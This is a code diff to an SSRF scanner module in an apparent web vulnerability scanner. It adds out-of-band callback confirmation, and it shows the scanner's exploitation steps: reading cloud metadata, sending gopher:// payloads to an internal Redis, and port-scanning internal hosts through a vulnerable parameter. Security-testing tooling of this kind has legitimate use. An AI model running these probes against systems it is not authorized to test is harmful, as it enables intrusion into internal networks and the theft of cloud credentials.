@@ -115,12 +115,19 @@ class SSRFScanner(BaseScanner):
         canary = getattr(self.config, "canary", "")
         exploit = getattr(self.config, "exploit", True)
         confirmed = False
+        # OOB 信标优先：每参数点唯一 token，回连可归属
+        oob = getattr(self.ctx, "oob", None)
+        oob_ok = oob is not None and oob.usable()
+        token = oob.register(f"ssrf:{pname}", url) if oob_ok else ""
 
         # 1) canary 检测（需要真实可控域）
-        if canary_usable(canary):
-            for probe in (f"http://{canary}/wvsssrf", f"https://{canary}/wvsssrf"):
+        if oob_ok or canary_usable(canary):
+            probes = ([oob.callback_url(token)] if oob_ok else
+                      [f"http://{canary}/wvsssrf",
+                       f"https://{canary}/wvsssrf"])
+            for probe in probes:
                 r = self._send(url, method, params, pname, probe)
-                if not r:
+                if r is None:
                     continue
                 body = r.text or ""
                 for sign in CONNECT_SIGNS:
@@ -132,7 +139,7 @@ class SSRFScanner(BaseScanner):
                                  tag=f"ssrf:{pname}@{url}")
                         confirmed = True
                         break
-                if canary in body:
+                if probe.split("/")[2] in body:
                     self.add("SSRF", "MEDIUM",
                              f"URL 参数 '{pname}' 回显注入地址；请在 collaborator 确认是否真实发起请求",
                              evidence=f"probe={probe} @ {url}", url=url,
@@ -143,12 +150,19 @@ class SSRFScanner(BaseScanner):
         else:
             # 占位域无法回连：仍用「连接错误特征」做启发式判断
             r = self._send(url, method, params, pname, "http://127.0.0.1:1/wvsssrf")
-            if r and any(re.search(s, r.text or "", re.I) for s in CONNECT_SIGNS):
+            if r is not None and any(re.search(s, r.text or "", re.I) for s in CONNECT_SIGNS):
                 self.add("SSRF", "MEDIUM",
                          f"参数 '{pname}' 疑似 SSRF（请求 127.0.0.1:1 返回连接错误特征）",
                          evidence=f"probe=http://127.0.0.1:1/wvsssrf @ {url}",
                          url=url, confidence="疑似", tag=f"ssrf:{pname}@{url}")
                 confirmed = True
+
+        if oob_ok and oob.hits(token=token):
+            self.add("SSRF", "CRITICAL",
+                     f"URL 参数 '{pname}' 触发 OOB 回连，SSRF 确认",
+                     evidence=f"token={token} @ {url}", url=url,
+                     confidence="确认", tag=f"ssrf-oob:{pname}@{url}")
+            confirmed = True
 
         if not exploit:
             return url if confirmed else None
@@ -156,7 +170,7 @@ class SSRFScanner(BaseScanner):
         # 2) 云元数据读取
         for label, probe, signs in METADATA_TARGETS:
             r = self._send(url, method, params, pname, probe)
-            body = (r.text or "") if r else ""
+            body = (r.text or "") if r is not None else ""
             if not body:
                 continue
             for sign in signs:
@@ -187,7 +201,7 @@ class SSRFScanner(BaseScanner):
 
         # 4) gopher 打 Redis
         r = self._send(url, method, params, pname, REDIS_GOPHER)
-        if r and re.search(r"redis_version|connected_clients", r.text or "", re.I):
+        if r is not None and re.search(r"redis_version|connected_clients", r.text or "", re.I):
             self.add("SSRF", "CRITICAL",
                      f"参数 '{pname}' 支持 gopher://，可经 SSRF 直接操作内网 Redis",
                      evidence=f"{REDIS_GOPHER}\n{self._snippet(r.text, 'redis_version')}",
@@ -206,12 +220,12 @@ class SSRFScanner(BaseScanner):
         """
         opened = []
         base = self._send(url, method, params, pname, "http://127.0.0.1:9/")
-        base_body = (base.text or "") if base else ""
+        base_body = (base.text or "") if base is not None else ""
         for host in INTERNAL_HOSTS:
             for port in INTERNAL_PORTS:
                 probe = f"http://{host}:{port}/"
                 r = self._send(url, method, params, pname, probe)
-                body = (r.text or "") if r else ""
+                body = (r.text or "") if r is not None else ""
                 if not body or body == base_body:
                     continue
                 if any(re.search(s, body, re.I) for s in CONNECT_SIGNS):
